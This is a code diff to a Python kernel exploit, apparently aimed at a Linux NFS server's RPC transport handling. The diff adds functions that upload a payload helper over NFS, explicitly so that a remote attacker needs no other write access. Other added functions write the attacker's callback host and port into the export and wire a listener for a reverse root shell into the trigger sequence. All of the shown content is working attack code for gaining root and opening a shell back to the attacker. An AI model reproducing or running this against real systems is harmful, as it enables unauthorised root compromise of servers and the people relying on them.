@@ -2060,12 +2060,46 @@ def vote_window(blob, ch, tag=""):
     return sl, info
 
 
-def shell_arm():
-    """Listen for the reverse root shell and tell the payload where to call.
+def install_helper():
+    """Upload experiments/tf2_payload.sh to CMD over NFS, so a remote attacker
+    does not need any out-of-band write access to the server."""
+    src = os.environ.get("TF_PAYLOAD_SRC") or os.path.join(HERE, "tf2_payload.sh")
+    try:
+        with open(src, "rb") as fh:
+            data = fh.read()
+        import nfs2root_final as F
+        F.write_file(HOST, PORT, CMD, data)
+        rec("helper_install", path=CMD, bytes=len(data))
+        log("[*] helper installed over NFS: %s (%d B)" % (CMD, len(data)))
+    except Exception as exc:                                # noqa: BLE001
+        log("[!] helper upload failed (%r); assuming %s is already in place"
+            % (exc, CMD))
 
-    The helper (/srv/nfs/shared/x) reads /tmp/tf_shell, written here by the
-    UNPRIVILEGED attacker, so the target host/port is chosen per run without
-    any root action on the attacker side."""
+
+def _shell_cfg_path():
+    """Server-side path of the callback config: next to the helper in the
+    export (the attacker can write it over NFS, unlike the server's /tmp)."""
+    return os.environ.get("TF_SHELL_EXPORT_CFG") or (
+        os.path.dirname(CMD) + "/.tf_shell")
+
+
+def shell_publish(host, port):
+    """Write "<host> <port>" into the export so the helper can call back,
+    whichever machine the attacker runs on.  Fixed-width record: a shorter
+    new value must not leave the tail of an older one."""
+    path = _shell_cfg_path()
+    data = (("%s %d" % (host, port)).ljust(63)[:63] + "\n").encode()
+    try:
+        import nfs2root_final as F
+        F.write_file(HOST, PORT, path, data)
+        rec("shell_publish", path=path, host=host, port=port)
+        log("[SH] callback config -> %s (%s:%d)" % (path, host, port))
+    except Exception as exc:                                # noqa: BLE001
+        log("[SH] could not write %s over NFS: %r" % (path, exc))
+
+
+def shell_arm():
+    """Listen for the reverse root shell and tell the payload where to call."""
     import socket as _sock
     ls = _sock.socket(_sock.AF_INET, _sock.SOCK_STREAM)
     ls.setsockopt(_sock.SOL_SOCKET, _sock.SO_REUSEADDR, 1)
@@ -2473,7 +2507,10 @@ def run_endgame(ch, args):
     if NO_TRIGGER:
         rec("trigger", skipped=True)
         return 0
-    ls = shell_arm()[0] if PAYLOAD == "shell" else None
+    ls = None
+    if PAYLOAD == "shell":
+        ls, sh_port = shell_arm()
+        shell_publish(SHELL_CONNECT, sh_port)
     log("[T] closing socket X (XPT_CLOSE -> svc_delete_xprt -> call_xpt_users)")
     global TRIGGERED
     TRIGGERED = True
@@ -2681,6 +2718,8 @@ def _drop_chain(ch):
 
 def main():
     global TRIGGERED
+    if os.environ.get("TF_EXPORT_DIR"):
+        install_helper()
     log("[*] tf2_endgame2 host=%s:%d mode=%s kc=%s boot=%s jsonl=%s retries=%d"
         % (HOST, PORT, MODE, KCX.on, BOOT_ID, JSONL, RETRIES))
     last_rc, ch = 9, None
